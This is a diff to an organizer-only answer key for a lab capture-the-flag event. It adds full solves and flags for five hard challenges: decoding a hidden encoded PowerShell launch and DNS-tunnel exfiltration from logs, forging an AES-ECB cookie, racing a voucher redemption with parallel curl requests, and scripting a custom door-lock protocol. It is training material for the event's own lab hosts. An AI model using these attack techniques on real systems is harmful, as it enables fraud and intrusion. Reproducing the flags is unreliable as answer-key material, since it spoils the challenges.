@@ -1,6 +1,6 @@
 # Answer Key (organizer reference - not for participants)
 
-Full solve steps + flags for all 28 challenges. Replace `<ip>` with the LAN
+Full solve steps + flags for all 33 challenges. Replace `<ip>` with the LAN
 IP printed by `./event.sh up`. Tiered hints (for participants) live in
 `ctfd-import/challenges.yml`, not here.
 
@@ -259,6 +259,81 @@ curl -s -b "badge=<New badge>" http://10.10.10.11:5000/ch11 | grep flag
 In a browser: DevTools, Application/Storage, Cookies, paste the new badge
 over the `badge` value, reload. `"alg": "none"` badges and edited payloads
 with the old signature are rejected.
+
+---
+
+## Hard (board challenges 29-33)
+
+Marked **Hard.** in their descriptions, 250-300 points, hints cost 15-50.
+Files come from `python3 extras/generate_all.py`. Cut & Paste and Double
+Spend are `/ch12` and `/ch13` in `webapp/app.py`; Lockpick is port 5151 in
+`recon/service.py`.
+
+### 29. Encoded Command (`sysmon_process.jsonl`) - `flag{3nc0d3d_tw1c3_st1ll_c4ught}`
+At 11:47 `WINWORD.EXE` opening `Invoice_TC-88213.docm` starts
+`powershell.exe -nop -w hidden -enc ...`, which then runs `whoami`,
+`net group "Domain Admins"`, `nltest` and `schtasks`.
+```
+grep WINWORD sysmon_process.jsonl | grep -o '\-enc [A-Za-z0-9+/=]*' | cut -d' ' -f2 | base64 -d | iconv -f UTF-16LE -t UTF-8 > stage1.txt
+grep -o "\$s='[^']*'" stage1.txt | cut -d"'" -f2 | base64 -d | gunzip     # $implant = 'flag{...}'
+```
+Decoys: `CcmExec.exe` runs `-EncodedCommand` twice (decodes to
+`Get-Service CcmExec ...`), and a scheduled task runs IT's `inventory.ps1`
+with plain `-File`. Stage 2 is inert (comments and variables only).
+
+### 30. Slow Leak (`dns_queries.log`) - `flag{dns_1s_4_l34ky_p1p3}`
+10.20.3.88 sends TXT queries `NNN-<30 base32 chars>.t.cdn-metrics.example`
+from 13:02, every 3-9 s, partly swapped and with 5 repeats.
+```
+grep cdn-metrics dns_queries.log | grep TXT | awk '{print $4}' | sort -u | cut -d. -f1 | cut -d- -f2 | tr -d '\n' | tr a-z A-Z | base32 -d
+```
+The result is `q4_payroll_summary.csv` with `# export key: flag{...}`.
+Decoys: `<32 hex>.avqs.av-vendor.example` antivirus lookups (random-looking
+but spread over many clients), and ordinary `static.cdn-metrics.example` A
+lookups from the same domain.
+
+### 31. Cut & Paste (`/ch12`, `ecb_helper.py`) - `flag{3cb_bl0cks_cut_4nd_p4st3d}`
+Cookie = hex(AES-128-ECB(`user=<name>&uid=<1000-9999>&role=guest` + PKCS#7));
+`&` and `=` are stripped from names.
+```
+python3 -i /challenges/ecb_helper.py
+>>> a = register("A" * 12)                           # [user=AAAAAAAAAAA][A&uid=NNNN&role=][guest+pad]
+>>> b = register("B" * 11 + "admin" + "\x0b" * 11)   # [user=BBBBBBBBBBB][admin+11x0b][...]
+>>> check(a[:32] + b[16:32])
+```
+A name of 43 A's shows two identical ciphertext blocks (the ECB tell).
+
+### 32. Double Spend (`/ch13`) - `flag{tw0_r3qu3sts_0n3_v0uch3r}`
+Redeem checks `redeemed`, sleeps 0.4 s ("payment gateway"), then credits and
+sets `redeemed`. Parallel requests all pass the check.
+```
+W=$(curl -s -o /dev/null -c - http://10.10.10.11:5000/ch13 | awk '$6 == "wallet" {print $7}')
+for i in 1 2 3 4; do curl -s -b wallet=$W -d code=WELCOME500 http://10.10.10.11:5000/ch13/redeem > /dev/null & done; wait
+curl -s -b wallet=$W -X POST http://10.10.10.11:5000/ch13/buy | grep flag
+```
+Wallets live in `/dev/shm/ch13_wallets.db` inside the webapp container
+(shared by the Gunicorn workers, gone on restart, pruned after 6 h). The slow
+step is capped at 3 at a time per worker, so racing never ties up every web
+thread; a "gateway busy" reply means try again with a new wallet.
+
+### 33. Lockpick (`door_capture.txt`, port 5151) - `flag{h4nd_r0ll3d_pr0t0c0l_p1ck3d}`
+Frame: `54 44` ("TD") | version `01` | command | sequence | length | payload |
+XOR of all previous bytes. Commands: 01 hello (name), 02 status, 03 open
+(token + door), 04 bye; replies set the high bit (81-84), errors are `ee`.
+The token in the hello reply is random per connection.
+```python
+import socket
+def f(cmd, seq, p):
+    b = b"TD" + bytes([1, cmd, seq, len(p)]) + p
+    x = 0
+    for c in b: x ^= c
+    return b + bytes([x])
+s = socket.create_connection(("10.10.10.10", 5151))
+s.sendall(f(1, 1, b"me")); token = s.recv(64)[6:-1]
+s.sendall(f(3, 2, token + b"server-room")); print(s.recv(128))
+```
+Errors are readable (`bad checksum or version`, `bad sequence number,
+expected N`, `bad session token`), which helps players debug.
 
 ---
 
